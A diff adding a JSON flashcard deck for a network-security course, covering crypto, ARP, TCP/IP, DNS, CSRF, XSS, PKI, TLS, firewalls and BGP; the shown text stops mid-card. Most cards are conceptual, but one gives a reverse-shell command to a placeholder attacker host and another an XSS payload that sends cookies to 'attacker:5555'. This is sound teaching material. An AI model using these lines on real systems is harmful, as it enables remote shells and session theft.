@@ -1,1 +1,1371 @@
-{}
+{
+ "l01": {
+  "title": "L1 · Introduction & Trust",
+  "cards": [
+   {
+    "q": "What is NOT covered in 50.020?",
+    "a": "System security, e.g. buffer overflows and memory corruption."
+   },
+   {
+    "q": "Responsible disclosure in one line?",
+    "a": "Tell the vendor with a deadline for a patch; go public after the deadline passes."
+   },
+   {
+    "q": "Why not full disclosure?",
+    "a": "Users are exposed before a patch exists."
+   },
+   {
+    "q": "Why not 'no disclosure' (vendor only)?",
+    "a": "Nothing forces the vendor to fix it."
+   },
+   {
+    "q": "Zoom localhost bug: root cause?",
+    "a": "A local web server on port 19421 accepted GET /launch from any web page; cross-site GETs need no user dialog, so any site could join you to a meeting."
+   },
+   {
+    "q": "Zoom hardened-runtime bug: impact?",
+    "a": "With library validation disabled, malware proxying libssl inherits Zoom's camera/mic permission."
+   },
+   {
+    "q": "Thompson's trojan step 1?",
+    "a": "Modify compiler source: insert a backdoor when compiling login, and re-insert this logic when compiling the compiler."
+   },
+   {
+    "q": "Thompson's trojan step 2?",
+    "a": "Compile to get a corrupt binary, then restore the clean source. Source audits now find nothing."
+   },
+   {
+    "q": "Lesson of Thompson's attack?",
+    "a": "Reading source is not enough: you must trust every tool that builds the binary."
+   },
+   {
+    "q": "Name three supply-chain style compromises from the lecture.",
+    "a": "ShadowHammer (BIOS/update, 2018), SolarWinds (updates, 2020), CrowdStrike incident (update, 2024)."
+   },
+   {
+    "q": "Define the Trusted Computing Base (TCB).",
+    "a": "The minimal part of the system assumed not compromised (hardware, TPM, TEE, hypervisor, OS, crypto…), on which security is built."
+   },
+   {
+    "q": "Threat model vs trust assumption?",
+    "a": "Threat model: the attacker's assumed resources, knowledge and capabilities.\nTrust assumption: what must be secure for the defence to work."
+   }
+  ]
+ },
+ "l02": {
+  "title": "L2 · Crypto Refresher",
+  "cards": [
+   {
+    "q": "Keystream reuse: what does c1 ⊕ c2 give?",
+    "a": "p1 ⊕ p2: the key cancels. Known p1 reveals p2."
+   },
+   {
+    "q": "Ciphertext modification on a stream cipher?",
+    "a": "Flipping ciphertext bit i flips plaintext bit i (malleable). Need a MAC."
+   },
+   {
+    "q": "Define semantic security.",
+    "a": "Attacker can't guess any plaintext bit better than random; the same plaintext encrypts to different ciphertexts each time."
+   },
+   {
+    "q": "Why is ECB insecure?",
+    "a": "Same plaintext block → same ciphertext block; leaks patterns (ECB penguin)."
+   },
+   {
+    "q": "CBC formula and parallelism?",
+    "a": "Cj = E_K(Pj ⊕ Cj−1), C0 = IV.\nEncryption sequential; decryption parallel."
+   },
+   {
+    "q": "CTR formula?",
+    "a": "Cj = E_K(IV + j − 1) ⊕ Pj. Parallel both ways; a stream-cipher mode."
+   },
+   {
+    "q": "CBC: what does flipping an IV bit do?",
+    "a": "Flips the same bit of the first plaintext block. Encryption ≠ integrity."
+   },
+   {
+    "q": "HMAC construction?",
+    "a": "H((K ⊕ opad) ‖ H((K ⊕ ipad) ‖ M)), ipad = 0x36…, opad = 0x5C…"
+   },
+   {
+    "q": "CBC-MAC caveat?",
+    "a": "Secure only for fixed-length messages (length-extension attack)."
+   },
+   {
+    "q": "Encrypt-and-MAC / MAC-then-Encrypt / Encrypt-then-MAC: who uses which?",
+    "a": "SSH / SSL-TLS ≤1.2 / IPsec. Encrypt-then-MAC is the recommended one."
+   },
+   {
+    "q": "Why is Encrypt-and-MAC not semantically secure?",
+    "a": "The MAC of the plaintext is deterministic and visible: same message → same tag."
+   },
+   {
+    "q": "DH: what is exchanged and why is it secure?",
+    "a": "g^a mod p and g^b mod p; both compute g^ab. Secure vs eavesdroppers (discrete log), NOT vs MITM unless authenticated."
+   },
+   {
+    "q": "RSA keys and operations?",
+    "a": "N = pq, ed ≡ 1 mod (p−1)(q−1). Enc C = M^e, Dec M = C^d, Sign Σ = M^d, Verify Σ^e = M (mod N)."
+   },
+   {
+    "q": "Three hash properties and generic costs (n-bit)?",
+    "a": "Preimage ~2^(n−1); second preimage ~2^(n−1); collision ~2^(n/2) (birthday)."
+   },
+   {
+    "q": "Birthday constants?",
+    "a": "50 %: 1.17·2^(n/2). 90 %: 2.146·2^(n/2). Birthdays: ~22.4 people."
+   },
+   {
+    "q": "SHA-1 strength and status?",
+    "a": "160-bit output → 80-bit collision strength; collisions found (2^63, 2017); retiring by 2030."
+   }
+  ]
+ },
+ "l03": {
+  "title": "L3 · Network Model & ARP Spoofing",
+  "cards": [
+   {
+    "q": "Circuit vs packet switching?",
+    "a": "Circuit: route reserved end-to-end for the call, dedicated resources (phone network).\nPacket: packets routed independently, shared, best effort (Internet)."
+   },
+   {
+    "q": "Data unit and address at each layer?",
+    "a": "Transport: segment, 16-bit port.\nNetwork: packet, 32-bit IPv4 / 128-bit IPv6.\nLink: frame, 48-bit MAC."
+   },
+   {
+    "q": "Which layer: HTTP, ICMP, ARP, TCP, DNS?",
+    "a": "HTTP application; ICMP network; ARP link; TCP transport; DNS application."
+   },
+   {
+    "q": "Structure of a MAC address?",
+    "a": "48 bits; first 3 octets = IEEE OUI (vendor), last 3 assigned by the vendor. Changeable in software."
+   },
+   {
+    "q": "What does a switch do?",
+    "a": "Learns MAC → port and forwards frames only to the destination's port; broadcasts unknown MACs."
+   },
+   {
+    "q": "MAC spoofing steps?",
+    "a": "Learn the target's MAC, set it on the rogue NIC, take the target offline."
+   },
+   {
+    "q": "Countermeasures to MAC spoofing?",
+    "a": "Block the switch port when the registered machine is off/unplugged; disallow duplicate MACs."
+   },
+   {
+    "q": "ARP request/reply format?",
+    "a": "Broadcast 'who has IP1? tell IP2'; reply 'IP1 is at MAC'. Responses are cached."
+   },
+   {
+    "q": "Why can ARP caches be poisoned?",
+    "a": "Stateless (accepts replies with no request), unauthenticated, hosts trust each other."
+   },
+   {
+    "q": "Why aren't static ARP entries the fix?",
+    "a": "They stop poisoning but are almost impossible to manage at scale."
+   },
+   {
+    "q": "How does ARP spoofing enable MITM on a switch?",
+    "a": "Gratuitous replies map Alice's IP and Bob's IP to the attacker's MAC; the switch delivers both directions to the attacker, who forwards and reads them."
+   },
+   {
+    "q": "Why was the telnet password visible?",
+    "a": "Telnet sends everything, including passwords, in plaintext."
+   }
+  ]
+ },
+ "l04": {
+  "title": "L4 · Packet Sniffing & Spoofing",
+  "cards": [
+   {
+    "q": "Promiscuous mode?",
+    "a": "NIC passes every frame to the kernel, not only those for its MAC. Called monitor mode on Wi-Fi."
+   },
+   {
+    "q": "What is BPF?",
+    "a": "Berkeley Packet Filter: filter written in user space, executed in the kernel; changeable without recompiling."
+   },
+   {
+    "q": "Why is BPF efficient?",
+    "a": "Unwanted packets are dropped in the kernel, avoiding copies and kernel/user switches."
+   },
+   {
+    "q": "Attach BPF to a socket?",
+    "a": "setsockopt(sock, SOL_SOCKET, SO_ATTACH_FILTER, &bpf, sizeof(bpf))."
+   },
+   {
+    "q": "Why PCAP over raw sockets?",
+    "a": "Portable API, human-readable Boolean filters, hides OS specifics (still uses raw sockets inside)."
+   },
+   {
+    "q": "Two steps of spoofing with a raw socket?",
+    "a": "Construct the packet (headers + payload) in a buffer; send it."
+   },
+   {
+    "q": "Purpose of IP_HDRINCL?",
+    "a": "Tells the kernel the buffer already contains the IP header, so your forged header is sent as-is."
+   },
+   {
+    "q": "Sniff-then-spoof procedure?",
+    "a": "Capture with PCAP, copy, swap src/dst (IP and ports), replace payload, send."
+   },
+   {
+    "q": "Scapy vs C?",
+    "a": "Scapy: easy to build packets, slow. C raw sockets: fast, complicated."
+   },
+   {
+    "q": "Big vs little endian?",
+    "a": "Big: MSB at lowest address. Little: MSB at highest address."
+   },
+   {
+    "q": "Network byte order?",
+    "a": "Big endian. Convert with htons/htonl/ntohs/ntohl."
+   },
+   {
+    "q": "Can remote machines poison a LAN's ARP caches?",
+    "a": "No: ARP isn't routed, the attacker must be on the LAN."
+   }
+  ]
+ },
+ "l05": {
+  "title": "L5 · IP, ICMP & TCP",
+  "cards": [
+   {
+    "q": "IP service model?",
+    "a": "Connectionless, unreliable best effort: packets may be lost, reordered, corrupted, duplicated."
+   },
+   {
+    "q": "Private IPv4 ranges?",
+    "a": "10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16."
+   },
+   {
+    "q": "Four IP vulnerabilities?",
+    "a": "No encryption, no integrity, no source authentication, no bandwidth limit."
+   },
+   {
+    "q": "Why is IP-based authentication (r-utilities) bad?",
+    "a": "Source IPs are trivially spoofed."
+   },
+   {
+    "q": "Ping ICMP types?",
+    "a": "Echo request type 8; echo reply type 0."
+   },
+   {
+    "q": "How does traceroute work?",
+    "a": "Increasing TTL; each router that drops the probe returns ICMP time exceeded (type 11)."
+   },
+   {
+    "q": "Ping of death?",
+    "a": "Oversized (>65,535 B) ping via fragments; reassembly overflowed buffers and crashed OSes."
+   },
+   {
+    "q": "Smurf attack?",
+    "a": "Echo request to a broadcast address with the victim's spoofed source; all hosts reply to the victim."
+   },
+   {
+    "q": "Amplification DDoS?",
+    "a": "Spoofed small requests (victim's IP) to open DNS/NTP servers, which send large responses to the victim; 10–1000×."
+   },
+   {
+    "q": "Why is amplification DDoS hard to stop?",
+    "a": "Anti-spoofing needs ~100 % deployment; amplifiers are third-party; blocking the protocol causes collateral damage."
+   },
+   {
+    "q": "Practical DDoS defences?",
+    "a": "Cloud scrubbing and CDNs (costly, trust issues with TLS keys); collaborative ISP defence (competitors)."
+   },
+   {
+    "q": "What is the TCB queue?",
+    "a": "Half-open connections (after SYN, before final ACK) are stored as TCBs in a dedicated queue."
+   },
+   {
+    "q": "TCP header length field unit?",
+    "a": "32-bit words; multiply by 4 for bytes."
+   },
+   {
+    "q": "Port ranges?",
+    "a": "0–1023 well-known; 1024–49151 user/registered; 49152–65535 dynamic."
+   },
+   {
+    "q": "Ports: SSH, Telnet, DNS, HTTP, HTTPS, NTP?",
+    "a": "22, 23, 53, 80, 443, 123."
+   }
+  ]
+ },
+ "l06": {
+  "title": "L6 · TCP/IP Attacks",
+  "cards": [
+   {
+    "q": "Port knocking weakness?",
+    "a": "Replay: record and repeat the knocks. Fix: time-dependent sequences. Brute force needs 65536^k guesses."
+   },
+   {
+    "q": "SYN flood goal?",
+    "a": "Fill the half-open queue so no new SYNs can be accepted."
+   },
+   {
+    "q": "Why random spoofed source IPs in a SYN flood?",
+    "a": "Avoid firewall blocking; SYN-ACKs to unassigned IPs are dropped so TCBs stay queued."
+   },
+   {
+    "q": "SYN flood symptom on the server?",
+    "a": "Many SYN_RECV entries (netstat), low CPU (top); only that service stops accepting connections."
+   },
+   {
+    "q": "SYN cookie layout?",
+    "a": "5-bit timestamp | 3-bit MSS | 24-bit MAC(server key; IPs, ports, timestamp). Sent as the server ISN."
+   },
+   {
+    "q": "How does the server validate a SYN cookie?",
+    "a": "Recompute the MAC and check that ack − 1 equals the cookie; only then create the TCB."
+   },
+   {
+    "q": "Fields needed for a spoofed RST or injected segment?",
+    "a": "Src/dst IP, src/dst port, sequence number within the receiver's window."
+   },
+   {
+    "q": "Why doesn't SSH stop RST attacks?",
+    "a": "SSH encrypts above TCP; the TCP header is in the clear. IPsec would protect it."
+   },
+   {
+    "q": "Reverse shell command and meaning?",
+    "a": "/bin/bash -i > /dev/tcp/ATT/9090 0<&1 2>&1: interactive shell with stdin, stdout, stderr over a TCP connection to the attacker."
+   },
+   {
+    "q": "Non-blind vs blind spoofing?",
+    "a": "Non-blind: same subnet, sniff seq numbers. Blind: off-path, must guess/infer seq numbers."
+   },
+   {
+    "q": "Why DoS the trusted host in r-utility spoofing?",
+    "a": "Otherwise it answers the server's SYN-ACK with RST and kills the spoofed connection."
+   },
+   {
+    "q": "Bad ISN choices?",
+    "a": "Constant, ISN++, hash of own IP, PRG seeded with destination IP: all predictable."
+   },
+   {
+    "q": "Seq inference: what does the malware provide?",
+    "a": "The 4-tuple (netstat, no root) and in/out-of-window feedback via the global DelayedACKLost counter."
+   },
+   {
+    "q": "How many probes to find a 32-bit seq?",
+    "a": "≤ 32 with binary search."
+   },
+   {
+    "q": "Defences to seq-number inference?",
+    "a": "Use SSL/TLS; remove unnecessary shared state; isolate state to kill the side channel."
+   }
+  ]
+ },
+ "l07": {
+  "title": "L7 · DNS Attacks",
+  "cards": [
+   {
+    "q": "How many root name servers, and what do they know?",
+    "a": "13 (A–M, each a distributed farm); they know the name servers of every TLD."
+   },
+   {
+    "q": "Zone vs domain?",
+    "a": "A zone is the part of the tree under one management authority; a domain with delegated subdomains spans several zones."
+   },
+   {
+    "q": "Master vs slave authoritative server?",
+    "a": "Master holds the master copy of zone records; slaves replicate it automatically."
+   },
+   {
+    "q": "/etc/hosts vs /etc/resolv.conf?",
+    "a": "hosts: static name→IP, checked first. resolv.conf: address of the local DNS server (often from DHCP)."
+   },
+   {
+    "q": "Five sections of a DNS message?",
+    "a": "Header (12 B, 16-bit ID), Question, Answer, Authority, Additional."
+   },
+   {
+    "q": "Why is attacking root servers hard?",
+    "a": "Highly distributed farms, and TLD NS records are cached ~48 h, so the attack must be long."
+   },
+   {
+    "q": "Which TLDs are easiest to DoS?",
+    "a": "Small country-code TLDs with weak infrastructure: can cut off a country."
+   },
+   {
+    "q": "Dyn 2016 attack?",
+    "a": "DDoS from an IoT botnet on a DNS provider; CNN, BBC, PayPal etc. unreachable."
+   },
+   {
+    "q": "DNSPod 2009 lesson?",
+    "a": "Buggy Baofeng clients re-queried rapidly after cache expiry, flooding China Telecom (20 provinces)."
+   },
+   {
+    "q": "What is anycast?",
+    "a": "Same IP prefix announced via BGP from many sites; clients reach the nearest; spreads DDoS load. Used by root DNS."
+   },
+   {
+    "q": "Attacks on a compromised host?",
+    "a": "Edit resolv.conf to use a malicious DNS server, or add /etc/hosts entries."
+   },
+   {
+    "q": "Local cache poisoning: condition for success when attacker can only sniff?",
+    "a": "Forged reply (sniffed ID/port) must arrive before the genuine reply."
+   },
+   {
+    "q": "Remote poisoning: chance per race with n forged replies (fixed port)?",
+    "a": "n/65536. 256 replies → 1/256."
+   },
+   {
+    "q": "BIND flaw that helped remote poisoning?",
+    "a": "Sent multiple simultaneous queries for the same name, each a separate target."
+   },
+   {
+    "q": "Main limit of remote reply flooding?",
+    "a": "Once the real answer is cached, wait for the TTL before another try."
+   }
+  ]
+ },
+ "l08": {
+  "title": "L8 · DNS Security & Privacy",
+  "cards": [
+   {
+    "q": "Kaminsky idea 1?",
+    "a": "Query a different non-existent name each time: never cached, always a fresh race."
+   },
+   {
+    "q": "Kaminsky idea 2?",
+    "a": "Put the poison in the Authority section: NS for the whole domain → attacker's server."
+   },
+   {
+    "q": "Kaminsky variant with subdomains?",
+    "a": "Query random subdomains of the target; forged NS/additional records are in-bailiwick, bypassing the bailiwick rule."
+   },
+   {
+    "q": "Fix for Kaminsky (2008)?",
+    "a": "Randomise the UDP source port too: attacker must match 16-bit ID + 16-bit port (2^32)."
+   },
+   {
+    "q": "Bailiwick rule?",
+    "a": "A server may only supply records within its own zone/authority; out-of-zone records are discarded (BIND, 1993)."
+   },
+   {
+    "q": "Malicious NS gives 'attacker32.com NS www.example.net' plus an IP for it. Result?",
+    "a": "NS record allowed; the out-of-zone IP is ignored and the resolver looks up www.example.net itself."
+   },
+   {
+    "q": "What does DNSSEC provide?",
+    "a": "Authentication and integrity of DNS data via signatures, chained from the root. Defeats cache poisoning."
+   },
+   {
+    "q": "DNSSEC efficiency trick?",
+    "a": "Pre-signed responses for every valid name."
+   },
+   {
+    "q": "Denial-of-existence problem?",
+    "a": "Can't pre-sign NXDOMAIN for every name; signing ranges (NSEC) enables zone enumeration; NSEC3 signs ranges of hashes."
+   },
+   {
+    "q": "Why does DNSSEC fail in practice?",
+    "a": "Large responses trigger TCP fallback that networks filter; users/browsers ignore validation errors."
+   },
+   {
+    "q": "DNSSEC vs TLS chains of trust?",
+    "a": "DNSSEC: DNS zone hierarchy (parent vouches for child). TLS: PKI (CAs)."
+   },
+   {
+    "q": "Why does HTTPS defeat DNS poisoning?",
+    "a": "The server at the poisoned IP can't present a valid certificate for the name and prove private-key possession."
+   },
+   {
+    "q": "DoT vs DoH?",
+    "a": "DoT: RFC 7858, TLS on port 853, easy to spot. DoH: RFC 8484, DNS in HTTPS on 443, mixed with web traffic."
+   },
+   {
+    "q": "DoH latency problem and fix?",
+    "a": "HTTPS handshake costs ~2–3 RTT; reuse established HTTPS sessions."
+   },
+   {
+    "q": "Policy concern with DoH?",
+    "a": "Power shifts from local resolvers (which filter/enforce policy) to a few global vendors who see all queries; malware uses DoH for C2."
+   }
+  ]
+ },
+ "l09": {
+  "title": "L9 · SOP, CORS & CSRF",
+  "cards": [
+   {
+    "q": "Define an origin.",
+    "a": "Scheme + host + port. All three must match."
+   },
+   {
+    "q": "What does SOP prevent?",
+    "a": "Scripts from one origin reading data (DOM, responses) from another origin."
+   },
+   {
+    "q": "http://a.com vs https://a.com: same origin?",
+    "a": "No: different scheme (and port)."
+   },
+   {
+    "q": "Limits of document.domain?",
+    "a": "Only a superdomain of itself, up to the base domain; both pages must set it; scheme/port must still match. Deprecated."
+   },
+   {
+    "q": "CORS simple request conditions?",
+    "a": "GET/POST/HEAD, safe headers, Content-Type form-urlencoded / multipart / text/plain."
+   },
+   {
+    "q": "CORS preflight?",
+    "a": "Browser sends OPTIONS (Access-Control-Request-Method/Headers) first; real request only if the server approves."
+   },
+   {
+    "q": "CORS credentialed requests?",
+    "a": "Response is ignored unless the server sends Access-Control-Allow-Credentials: true."
+   },
+   {
+    "q": "Root cause of CSRF?",
+    "a": "Browsers attach cookies to cross-site requests, so the server can't tell same-site from cross-site requests."
+   },
+   {
+    "q": "CSRF on GET: how?",
+    "a": "Tag that loads a URL, e.g. <img src='…/transfer?to=…&amount=…'> on the attacker's page."
+   },
+   {
+    "q": "CSRF on POST: how?",
+    "a": "JavaScript builds a hidden form and auto-submits it on page load."
+   },
+   {
+    "q": "Referer-header defence weakness?",
+    "a": "Often stripped for privacy; unreliable."
+   },
+   {
+    "q": "SameSite Strict vs Lax?",
+    "a": "Strict: cookie never sent cross-site. Lax: sent only on safe top-level navigations (link clicks)."
+   },
+   {
+    "q": "Why do secret tokens work?",
+    "a": "Random per-user secret embedded in pages; attacker pages can't read it because of SOP."
+   },
+   {
+    "q": "Elgg's token?",
+    "a": "__elgg_ts + __elgg_token = MD5(site secret, timestamp, session ID, random session string)."
+   },
+   {
+    "q": "Do SOP/CORS or HTTPS stop CSRF?",
+    "a": "No. SOP blocks reading responses, not sending requests; HTTPS still delivers the forged request to the real server."
+   }
+  ]
+ },
+ "l10": {
+  "title": "L10 · Cross-Site Scripting",
+  "cards": [
+   {
+    "q": "XSS vs CSRF in one line?",
+    "a": "CSRF: attacker's page makes the browser send requests. XSS: attacker's code runs inside the target site's page via the server."
+   },
+   {
+    "q": "What can injected XSS code do?",
+    "a": "Read/modify page content, read the site's cookies, send requests as the user."
+   },
+   {
+    "q": "Samy worm facts?",
+    "a": "MySpace 2005; 'samy is my hero' + friend request + self-copy; 1 million users in 20 hours."
+   },
+   {
+    "q": "Reflected XSS?",
+    "a": "Site echoes input (e.g. search?input=<script>…) into the response; victim clicks a crafted link."
+   },
+   {
+    "q": "Stored XSS?",
+    "a": "Payload saved on the server (profile, comment) and served to every viewer."
+   },
+   {
+    "q": "Three kinds of XSS damage?",
+    "a": "Web defacing, spoofing requests, stealing information (cookies, personal data)."
+   },
+   {
+    "q": "Steal a cookie with XSS?",
+    "a": "Script writes <img src=http://attacker:5555?c=document.cookie>; the GET leaks it."
+   },
+   {
+    "q": "Why do CSRF tokens fail against XSS?",
+    "a": "Same-origin script reads the token (e.g. elgg.security.token) from the page."
+   },
+   {
+    "q": "How does the worm get the viewer's GUID?",
+    "a": "From the page's JavaScript: elgg.session.user.guid."
+   },
+   {
+    "q": "DOM approach to self-propagation?",
+    "a": "<script id='worm'>, read document.getElementById('worm').innerHTML, add the tags back, encodeURIComponent, post into the victim's profile."
+   },
+   {
+    "q": "Why is the worm's closing script tag built from two strings joined with +?",
+    "a": "A literal closing script tag would end the script block early in the HTML parser."
+   },
+   {
+    "q": "Link approach?",
+    "a": "Inject <script src='http://…/xssworm.js'>; the worm only copies that tag."
+   },
+   {
+    "q": "Filter vs encode?",
+    "a": "Filter removes code (hard: many embedding tricks; use jsoup). Encode turns < > into entities so code is displayed, not run (htmlspecialchars)."
+   },
+   {
+    "q": "CSP's core idea?",
+    "a": "Separate code from data: forbid inline scripts; only load scripts from allowed origins (script-src 'self' example.com)."
+   },
+   {
+    "q": "CSP nonce?",
+    "a": "script-src 'nonce-RANDOM': only <script nonce=RANDOM> runs. Random per response, so injected code can't match. Hashes also possible."
+   }
+  ]
+ },
+ "l11": {
+  "title": "L11 · PKI Security",
+  "cards": [
+   {
+    "q": "What if a public key isn't authenticated?",
+    "a": "Attacker substitutes their own key: MITM on encryption, forged signatures accepted as Alice's."
+   },
+   {
+    "q": "Minimum certificate contents?",
+    "a": "Identity, public key, validity window, CA signature (plus serial, purpose, algorithms)."
+   },
+   {
+    "q": "Single-CA vs multi-CA PKI?",
+    "a": "Single: one trusted CA (organisation), key pre-installed; single point of failure.\nMulti: many CAs (web); any can sign for any domain."
+   },
+   {
+    "q": "How many roots did IE trust in 2012?",
+    "a": "337 root and 1,510 intermediate CA certificates. macOS/iOS: 170+ roots."
+   },
+   {
+    "q": "Self-signed vs DV vs EV?",
+    "a": "Self-signed: no validation, free. DV: proves domain control only (Let's Encrypt free). EV: strict identity check, owner name shown, $1,000+."
+   },
+   {
+    "q": "Weakest-link problem?",
+    "a": "Compromise of any trusted CA allows valid certificates for any site."
+   },
+   {
+    "q": "eDellRoot?",
+    "a": "Dell laptops trusted a self-signed root whose private key shipped with them; anyone could forge certs (e.g. PayPal) for MITM."
+   },
+   {
+    "q": "Compelled certificates?",
+    "a": "Governments force a CA to give law enforcement a sub-CA certificate/key for SSL MITM."
+   },
+   {
+    "q": "CRL pros/cons?",
+    "a": "Simple; but stale between updates and clients may miss updates. Delta CRLs carry changes."
+   },
+   {
+    "q": "Short-lived certificates?",
+    "a": "Validity of a few days; revocation = not renewing. Heavy overhead for CAs and domains."
+   },
+   {
+    "q": "OCSP cons and fix?",
+    "a": "Load on CA and privacy leak (CA sees which sites you visit). Fix: OCSP stapling by the server."
+   },
+   {
+    "q": "Perspectives?",
+    "a": "Notary servers record each site's certificate history; clients compare. Detects MITM; costs an extra connection and privacy."
+   },
+   {
+    "q": "Convergence?",
+    "a": "Perspectives + 2-step onion routing: N1 knows who, N2 knows what."
+   },
+   {
+    "q": "Certificate Transparency goal?",
+    "a": "Public, verifiable, append-only logs of all certs; browsers reject unlogged certs; enables fast detection of mis-issuance. Not revocation."
+   },
+   {
+    "q": "Merkle tree in CT?",
+    "a": "Leaves = certs, root = tree head (signed: STH). Inclusion proof = sibling hashes; consistency proof = new tree extends old."
+   },
+   {
+    "q": "SCT and MMD?",
+    "a": "Signed Certificate Timestamp: log's promise to include the cert within the Maximum Merge Delay (e.g. 24 h)."
+   },
+   {
+    "q": "New CT concern?",
+    "a": "DNS leak: private subdomains become public (enumeration)."
+   }
+  ]
+ },
+ "l12": {
+  "title": "L12 · TLS & HTTPS",
+  "cards": [
+   {
+    "q": "Why session keys rather than permanent keys?",
+    "a": "Prevent replay; a leaked session key doesn't expose the long-term key."
+   },
+   {
+    "q": "TLS's two sub-protocols?",
+    "a": "Handshake (negotiate, establish keys with public-key crypto) and Record (protect data)."
+   },
+   {
+    "q": "TLS 1.2 master key?",
+    "a": "h(S, rA, rB) where S is the premaster sent encrypted under the server's public key."
+   },
+   {
+    "q": "Purpose of the Finished messages?",
+    "a": "MAC over all handshake messages with the master-derived key: detect tampering, prevent downgrade."
+   },
+   {
+    "q": "Record protocol order?",
+    "a": "Fragment → compress → MAC → encrypt → TLS header. MAC-then-Encrypt; header unprotected."
+   },
+   {
+    "q": "Renegotiation attack result?",
+    "a": "Server glues attacker's prefix to the victim's request: integrity lost, confidentiality kept. Fixed by RFC 5746; TLS 1.3 removed renegotiation."
+   },
+   {
+    "q": "TLS 1.3 key changes?",
+    "a": "No weak/non-PFS suites (RC4, CBC, static RSA), AEAD only, no renegotiation, no compression, encrypted handshake and certificate."
+   },
+   {
+    "q": "FREAK / Logjam?",
+    "a": "MITM downgrades to EXPORT suites; client accepts a 512-bit key (RSA_EXPORT / DHE_EXPORT)."
+   },
+   {
+    "q": "POODLE?",
+    "a": "Attacker breaks connections; browser voluntarily retries down to SSL 3.0. Fix: TLS_FALLBACK_SCSV."
+   },
+   {
+    "q": "Lucky 13 / BEAST class?",
+    "a": "MAC-then-encrypt padding oracles: timing/error leaks plaintext. Fix: AEAD."
+   },
+   {
+    "q": "CRIME / BREACH?",
+    "a": "Compression side channel: matching guess → shorter ciphertext. TLS compression removed; BREACH (HTTP) unfixed."
+   },
+   {
+    "q": "Bleichenbacher → DROWN → ROBOT?",
+    "a": "RSA PKCS#1 v1.5 padding oracle patched for 19 years; TLS 1.3 removed RSA key transport."
+   },
+   {
+    "q": "ALPACA?",
+    "a": "TLS authenticates the cert name, not the service; redirect to FTP/mail server with shared cert. Fix: enforce ALPN/SNI."
+   },
+   {
+    "q": "SNI vs ECH?",
+    "a": "SNI sends server_name in plaintext (virtual hosting); ECH encrypts ClientHello with a key from DNS."
+   },
+   {
+    "q": "SSL stripping?",
+    "a": "MITM rewrites https links/redirects/forms to http; victim speaks HTTP to attacker, attacker HTTPS to server."
+   },
+   {
+    "q": "HSTS?",
+    "a": "Strict-Transport-Security header: always HTTPS, refuse invalid certs; first visit protected only by the preload list."
+   },
+   {
+    "q": "Mixed content risk?",
+    "a": "HTTP script on an HTTPS page can be modified en route to hijack the session."
+   },
+   {
+    "q": "Traffic analysis on HTTPS?",
+    "a": "Packet lengths/timing reveal page state (only ≤256 B padding); no easy fix."
+   }
+  ]
+ },
+ "l13": {
+  "title": "L13 · Firewalls",
+  "cards": [
+   {
+    "q": "Three firewall requirements?",
+    "a": "All inter-zone traffic passes through it; only policy-authorised traffic passes; the firewall itself resists penetration."
+   },
+   {
+    "q": "Three policy controls?",
+    "a": "User control (role), service control (address/protocol/port), direction control (inbound/outbound)."
+   },
+   {
+    "q": "Deny vs reject?",
+    "a": "Deny drops silently; reject drops and informs the source via ICMP."
+   },
+   {
+    "q": "Ingress vs egress filtering?",
+    "a": "Ingress: inspect incoming traffic to protect the inside. Egress: inspect outgoing traffic (e.g. block social media)."
+   },
+   {
+    "q": "Packet filter vs stateful vs application firewall?",
+    "a": "Headers only, no state / tracks connection state table / inspects up to application layer via a proxy."
+   },
+   {
+    "q": "Two Linux mechanisms for kernel packet filtering?",
+    "a": "Netfilter hooks + Loadable Kernel Modules."
+   },
+   {
+    "q": "Netfilter verdicts?",
+    "a": "NF_ACCEPT, NF_DROP, NF_QUEUE (to user space), NF_STOLEN (module takes over), NF_REPEAT."
+   },
+   {
+    "q": "Five IPv4 Netfilter hooks?",
+    "a": "PRE_ROUTING, LOCAL_IN, FORWARD, LOCAL_OUT, POST_ROUTING."
+   },
+   {
+    "q": "iptables tables?",
+    "a": "filter (INPUT/FORWARD/OUTPUT), nat, mangle."
+   },
+   {
+    "q": "Block incoming telnet with iptables?",
+    "a": "iptables -A INPUT -p tcp --dport 23 -j DROP"
+   },
+   {
+    "q": "Add 5 to every packet's TTL?",
+    "a": "mangle table, PREROUTING chain: iptables -t mangle -A PREROUTING -j TTL --ttl-inc 5"
+   },
+   {
+    "q": "Why does the owner match only work on OUTPUT?",
+    "a": "Only locally generated packets have an owning user/process."
+   },
+   {
+    "q": "conntrack states?",
+    "a": "NEW, ESTABLISHED, RELATED (e.g. FTP data↔control), INVALID."
+   },
+   {
+    "q": "SSH local forward to telnet work via apollo?",
+    "a": "ssh -L 8000:work:23 user@apollo; then telnet localhost 8000."
+   },
+   {
+    "q": "Dynamic port forwarding?",
+    "a": "ssh -D 9000 user@home makes localhost:9000 a SOCKS proxy; client must support SOCKS."
+   },
+   {
+    "q": "How does a proxy evade egress filtering?",
+    "a": "The firewall only sees the proxy's destination address, not the real site."
+   }
+  ]
+ },
+ "l14": {
+  "title": "L14 · Internet Routing (BGP)",
+  "cards": [
+   {
+    "q": "What is an AS?",
+    "a": "One or more IP prefixes under one administrative domain, run by one or more operators; identified by a 16-bit ASN."
+   },
+   {
+    "q": "SUTD's ASN?",
+    "a": "55919 (SingTel 7473, NUS 7472, Google 15169)."
+   },
+   {
+    "q": "BGP in one line?",
+    "a": "De facto inter-domain protocol: path-vector, policy-based, manually configured, globally visible, driven by economics."
+   },
+   {
+    "q": "Customer/provider vs peer?",
+    "a": "Customer pays provider. Peers don't pay each other; a peer won't transit traffic between two other peers."
+   },
+   {
+    "q": "BGP route selection order?",
+    "a": "Highest local pref → shortest AS path → lowest IGP cost to egress → lowest router ID."
+   },
+   {
+    "q": "Export rules?",
+    "a": "Customer routes to everyone; peer/provider routes only to customers."
+   },
+   {
+    "q": "Anycast?",
+    "a": "Multiple sites announce the same prefix; each AS routes to the nearest (root DNS)."
+   },
+   {
+    "q": "Three BGP attacks?",
+    "a": "Prefix theft, AS-path truncation, AS-path alteration."
+   },
+   {
+    "q": "Prefix hijack and its tell-tale?",
+    "a": "Attacker originates the victim's prefix ([M]); causes a MOAS anomaly, detectable."
+   },
+   {
+    "q": "One-hop hijack?",
+    "a": "Attacker claims a direct link to the origin ([M G]); valid origin, fake shorter path."
+   },
+   {
+    "q": "Interception success condition?",
+    "a": "No AS on the hijacker's own route to the prefix adopts the bogus route."
+   },
+   {
+    "q": "YouTube 2008 vs Twitter 2022?",
+    "a": "Pakistan's YouTube hijack spread globally via PCCW; Russia's Twitter hijack barely spread thanks to RPKI."
+   },
+   {
+    "q": "RPKI vs BGPsec?",
